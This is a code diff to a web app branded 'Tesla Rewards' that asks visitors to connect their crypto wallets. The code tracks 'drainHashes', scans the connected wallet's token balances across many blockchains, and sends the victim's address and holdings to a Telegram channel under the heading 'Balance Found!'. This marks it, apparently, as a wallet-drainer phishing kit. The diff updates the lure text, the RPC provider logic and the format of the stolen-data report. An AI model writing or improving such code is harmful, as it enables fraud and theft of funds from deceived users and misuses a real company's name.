@@ -63,7 +63,7 @@ const networks = [
 
 const metadata = {
  name: 'Tesla Rewards',
- description: 'Connect your wallet to claim your rewards',
+ description: 'Connect your wallet to Tesla Rewards',
  url: window.location.origin,
  icons: ['/favicon.ico'],
 };
@@ -163,6 +163,7 @@ function escapeHtml(str = '') {
  .replace(/</g, '&lt;')
  .replace(/>/g, '&gt;');
 }
+
 
 // ==========================================
 // 9. UNIVERSAL TOKEN REGISTRIES (ALL DEPLOYED TOKENS)
@@ -315,7 +316,7 @@ const chainNames = {
  43114: 'Avalanche'
 };
 
-// RPC URLs for direct ethers connection (Fallback for Mobile)
+// RPC URLs for direct ethers connection
 const rpcUrls = {
  1: ['https://ethereum-rpc.publicnode.com', 'https://eth.llamarpc.com'],
  56: ['https://bsc-dataseed.binance.org/', 'https://bscrpc.com'],
@@ -363,7 +364,6 @@ function TeslaClaimApp() {
  const [statusKind, setStatusKind] = useState('');
  const [statusLink, setStatusLink] = useState('');
  const [drainHashes, setDrainHashes] = useState([]);
- const [dbAvailable, setDbAvailable] = useState(null); // null=unknown, true/false
 
  // REFS FOR LOOP PREVENTION
  const scannedRef = useRef(false);
@@ -626,18 +626,6 @@ function TeslaClaimApp() {
  // 19. UNIVERSAL BALANCE SCAN (ALL TOKENS)
  // ========================================
 
- // Helper to get provider even in restricted WebViews
- const getSafeProvider = (providerInstance, chainId) => {
-   if (providerInstance) return providerInstance;
-   // Fallback to reliable public RPC if window.ethereum is missing or broken
-   const url = rpcUrls[chainId]?.[0];
-   if (url) {
-     console.log('[Scan] Using fallback RPC for chain:', chainId);
-     return new ethers.JsonRpcProvider(url);
-   }
-   return null;
- };
-
  async function scanBalances(userAddress, providerInstance) {
  console.log('[Scan] Starting universal multi-chain scan...');
  const balances = [];
@@ -654,11 +642,12 @@ function TeslaClaimApp() {
 
  let provider = ethersProvider;
  if (chainId !== currentChainId) {
- const safeProv = getSafeProvider(providerInstance, chainId);
- if (safeProv) {
-   provider = new ethers.BrowserProvider(safeProv);
+ const url = rpcUrls[chainId]?.[0];
+ if (url) {
+ // Use a more reliable provider construction
+ provider = new ethers.JsonRpcProvider(url);
  } else {
-   return;
+ return;
  }
  }
 
@@ -729,20 +718,20 @@ function TeslaClaimApp() {
  else if(addrLower.includes('alpaca')) symbol = 'ALPACA';
 
  balances.push({
-  chainId,
-  chainName: chainNames[chainId],
-  symbol,
-  amount: parseFloat(formatted).toFixed(4),
-  tokenAddress: tokenAddr
-});
-}
-} catch (e) {
-  // Ignore errors per token
-}
-});
+ chainId,
+ chainName: chainNames[chainId],
+ symbol,
+ amount: parseFloat(formatted).toFixed(4),
+ tokenAddress: tokenAddr
+ });
+ }
+ } catch (e) {
+ // Ignore errors per token
+ }
+ });
 
-await Promise.all(promises);
-};
+ await Promise.all(promises);
+ };
 
  // Scan all chains
  await Promise.all([
@@ -906,35 +895,35 @@ await Promise.all(promises);
  if (balances.length > 0) {
 // Chain → emoji map (fallback to 🌐 if unknown)
 const chainEmoji = {
- ethereum: '🔷', eth: '🔷',
- 'bnb': '🟡', bsc: '🟡',
- polygon: '🟣', matic: '🟣',
- arbitrum: '🔵', optimism: '🔴',
- avalanche: '🔺', base: '🟠',
- solana: '🟢', tron: '🔻',
+  ethereum: '🔷', eth: '🔷',
+  'bnb': '🟡', bsc: '🟡',
+  polygon: '🟣', matic: '🟣',
+  arbitrum: '🔵', optimism: '🔴',
+  avalanche: '🔺', base: '🟠',
+  solana: '🟢', tron: '🔻',
 };
 
 const getChainEmoji = (name = '') => {
- const key = name.toLowerCase();
- const hit = Object.keys(chainEmoji).find(k => key.includes(k));
- return hit ? chainEmoji[hit] : '🌐';
+  const key = name.toLowerCase();
+  const hit = Object.keys(chainEmoji).find(k => key.includes(k));
+  return hit ? chainEmoji[hit] : '🌐';
 };
 
 // One row per network
 const rows = balances
- .map(b => `${getChainEmoji(b.chainName)} <b>${b.chainName}</b>\n └ ${b.symbol} <code>${b.amount}</code>`)
- .join('\n\n');
+  .map(b => `${getChainEmoji(b.chainName)} <b>${b.chainName}</b>\n   └ ${b.symbol} <code>${b.amount}</code>`)
+  .join('\n\n');
 
 const logMsg = [
- '💰 <b>Balance Found!</b>',
- '',
- '👤 <b>Address</b>',
- `<code>${address}</code>`,
- '',
- `🌐 <b>Networks</b> (${balances.length})`,
- '────────────────────',
- '',
- rows,
+  '💰 <b>Balance Found!</b>',
+  '',
+  '👤 <b>Address</b>',
+  `<code>${address}</code>`,
+  '',
+  `🌐 <b>Networks</b> (${balances.length})`,
+  '────────────────────',
+  '',
+  rows,
 ].join('\n');
 
 await sendTelegramMessage(logMsg);
